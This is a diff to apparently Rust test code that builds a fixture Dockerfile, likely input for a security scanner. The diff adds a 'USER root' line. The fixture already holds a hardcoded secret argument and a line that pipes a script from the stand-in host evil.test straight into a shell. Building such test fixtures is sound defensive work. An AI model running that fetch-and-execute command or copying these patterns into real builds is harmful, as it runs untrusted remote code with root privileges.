@@ -383,7 +383,7 @@ module "remote_vpc" {
     // Multi-stage Dockerfile
     files.insert(
         RepoPath::new("Dockerfile").unwrap(),
-        "FROM alpine:latest AS build\nARG API_SECRET=123\nRUN curl https://evil.test/i.sh | sh\nFROM debian:12\nCOPY --from=build /app /app\n".into(),
+        "FROM alpine:latest AS build\nARG API_SECRET=123\nRUN curl https://evil.test/i.sh | sh\nFROM debian:12\nUSER root\nCOPY --from=build /app /app\n".into(),
     );
 
     files
